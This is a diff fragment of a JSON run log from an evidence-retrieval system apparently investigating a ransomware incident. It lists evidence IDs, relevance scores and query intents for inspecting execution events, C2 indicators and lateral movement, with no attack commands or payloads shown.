+        "E0196",
+        "E0180",
+        "E0199",
+        "E0267",
+        "E0258",
+        "E0299",
+        "E0217",
+        "E0406",
+        "E0228",
+        "E0318",
+        "E0223",
+        "E0425",
+        "E0351",
+        "E0140",
+        "E0120",
+        "E0235",
+        "E0144",
+        "E0219",
+        "E0162",
+        "E0431",
+        "E0352",
+        "E0405",
+        "E0335",
+        "E0212",
+        "E0367",
+        "E0130"
+      ],
+      "n_selected": 32,
+      "per_turn": [
+        {
+          "kernel": "ECRAG",
+          "mode": "step_query_evidence_centric_expand_rerank",
+          "selected_evidence_ids": [
+            "E0389",
+            "E0221",
+            "E0289",
+            "E0188",
+            "E0370",
+            "E0157",
+            "E0196",
+            "E0180",
+            "E0199",
+            "E0267",
+            "E0258",
+            "E0299",
+            "E0217",
+            "E0406",
+            "E0228",
+            "E0318",
+            "E0223",
+            "E0425",
+            "E0351",
+            "E0140",
+            "E0120",
+            "E0235",
+            "E0144",
+            "E0219",
+            "E0162",
+            "E0431",
+            "E0352",
+            "E0405",
+            "E0335",
+            "E0212",
+            "E0367",
+            "E0130"
+          ],
+          "scores": [
+            {
+              "evidence_id": "E0352",
+              "score": 3.2343
+            },
+            {
+              "evidence_id": "E0130",
+              "score": 3.2115
+            },
+            {
+              "evidence_id": "E0199",
+              "score": 3.2056
+            },
+            {
+              "evidence_id": "E0144",
+              "score": 3.2037
+            },
+            {
+              "evidence_id": "E0196",
+              "score": 3.2029
+            },
+            {
+              "evidence_id": "E0162",
+              "score": 3.2024
+            },
+            {
+              "evidence_id": "E0180",
+              "score": 3.2018
+            },
+            {
+              "evidence_id": "E0217",
+              "score": 3.1628
+            },
+            {
+              "evidence_id": "E0219",
+              "score": 3.1628
+            },
+            {
+              "evidence_id": "E0223",
+              "score": 3.16
+            },
+            {
+              "evidence_id": "E0221",
+              "score": 3.1574
+            },
+            {
+              "evidence_id": "E0370",
+              "score": 3.1361
+            },
+            {
+              "evidence_id": "E0235",
+              "score": 3.1355
+            },
+            {
+              "evidence_id": "E0228",
+              "score": 3.1352
+            },
+            {
+              "evidence_id": "E0318",
+              "score": 3.1343
+            },
+            {
+              "evidence_id": "E0351",
+              "score": 3.1145
+            },
+            {
+              "evidence_id": "E0405",
+              "score": 3.1143
+            },
+            {
+              "evidence_id": "E0289",
+              "score": 3.1141
+            },
+            {
+              "evidence_id": "E0299",
+              "score": 3.114
+            },
+            {
+              "evidence_id": "E0188",
+              "score": 3.0971
+            },
+            {
+              "evidence_id": "E0140",
+              "score": 3.093
+            },
+            {
+              "evidence_id": "E0212",
+              "score": 3.0875
+            },
+            {
+              "evidence_id": "E0367",
+              "score": 3.072
+            },
+            {
+              "evidence_id": "E0157",
+              "score": 3.0545
+            },
+            {
+              "evidence_id": "E0431",
+              "score": 2.8013
+            },
+            {
+              "evidence_id": "E0120",
+              "score": 2.7629
+            },
+            {
+              "evidence_id": "E0406",
+              "score": 2.5583
+            },
+            {
+              "evidence_id": "E0425",
+              "score": 2.5581
+            },
+            {
+              "evidence_id": "E0389",
+              "score": 2.5368
+            },
+            {
+              "evidence_id": "E0335",
+              "score": 2.5364
+            },
+            {
+              "evidence_id": "E0258",
+              "score": 2.5363
+            },
+            {
+              "evidence_id": "E0267",
+              "score": 2.536
+            }
+          ],
+          "action_type": "query_evidence",
+          "original_query_intent": "Find initial execution events, suspicious process starts, or network connections indicating the start of an attack.",
+          "cleaned_query_intent": "Find initial execution events, suspicious process starts, or network connections indicating the start of an attack."
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0221",
+            "E0289",
+            "E0370",
+            "E0120"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0221",
+            "E0289",
+            "E0370",
+            "E0120"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0221",
+            "E0289",
+            "E0370",
+            "E0120"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "Inspect E0221, E0289, E0370, and E0120 to get full entity details for ransomware files, C2 URLs, and initial malware detection.",
+          "cleaned_query_intent": "Inspect E0221, E0289, E0370, and E0120 to get full entity details for ransomware files, C2 URLs, and initial malware detection."
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0212",
+            "E0140",
+            "E0157",
+            "E0431"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0212",
+            "E0140",
+            "E0157",
+            "E0431"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0212",
+            "E0140",
+            "E0157",
+            "E0431"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "Inspect E0212, E0140, E0157, and E0431 to get full details on lateral movement, credential access, and tool usage.",
+          "cleaned_query_intent": "Inspect E0212, E0140, E0157, and E0431 to get full details on lateral movement, credential access, and tool usage."
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0221",
+            "E0217",
+            "E0223",
+            "E0219",
+            "E0406",
+            "E0425",
+            "E0370",
+            "E0318",
+            "E0228",
+            "E0235",
+            "E0289",
+            "E0299",
+            "E0351",
+            "E0405",
+            "E0367",
+            "E0389",
+            "E0267",
+            "E0258",
+            "E0335",
+            "E0352",
+            "E0188",
+            "E0196",
+            "E0180",
+            "E0199",
+            "E0144",
+            "E0162",
+            "E0130",
+            "E0120",
+            "E0157",
+            "E0140",
+            "E0212",
+            "E0431"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0221",
+            "E0217",
+            "E0223",
+            "E0219",
+            "E0406",
+            "E0425",
+            "E0370",
+            "E0318",
+            "E0228",
+            "E0235",
+            "E0289",
+            "E0299",
+            "E0351",
+            "E0405",
+            "E0367",
+            "E0389",
+            "E0267",
+            "E0258",
+            "E0335",
+            "E0352",
+            "E0188",
+            "E0196",
+            "E0180",
+            "E0199",
+            "E0144",
+            "E0162",
+            "E0130",
+            "E0120",
+            "E0157",
+            "E0140",
+            "E0212",
+            "E0431"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0221",
+            "E0217",
+            "E0223",
+            "E0219",
+            "E0406",
+            "E0425",
+            "E0370",
+            "E0318",
+            "E0228",
+            "E0235",
+            "E0289",
+            "E0299",
+            "E0351",
+            "E0405",
+            "E0367",
+            "E0389",
+            "E0267",
+            "E0258",
+            "E0335",
+            "E0352",
+            "E0188",
+            "E0196",
+            "E0180",
+            "E0199",
+            "E0144",
+            "E0162",
+            "E0130",
+            "E0120",
+            "E0157",
+            "E0140",
+            "E0212",
+            "E0431"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "Inspect E0221, E0217, E0223, E0219, E0406, E0425, E0370, E0318, E0228, E0235, E0289, E0299, E0351, E0405, E0367, E0389, E0267, E0258, E0335, E0352, E0188, E0196, E0180, E0199, E0144, E0162, E0130, E0120, E0157, E0140, E0212, E0431 to confirm details for all steps.",
+          "cleaned_query_intent": "Inspect E0221, E0217, E0223, E0219, E0406, E0425, E0370, E0318, E0228, E0235, E0289, E0299, E0351, E0405, E0367, E0389, E0267, E0258, E0335, E0352, E0188, E0196, E0180, E0199, E0144, E0162, E0130, E0120, E0157, E0140, E0212, E0431 to confirm details for all steps."
+        }
+      ]
+    },
+    "latency_sec": 88.20838952064514
+  }
+}
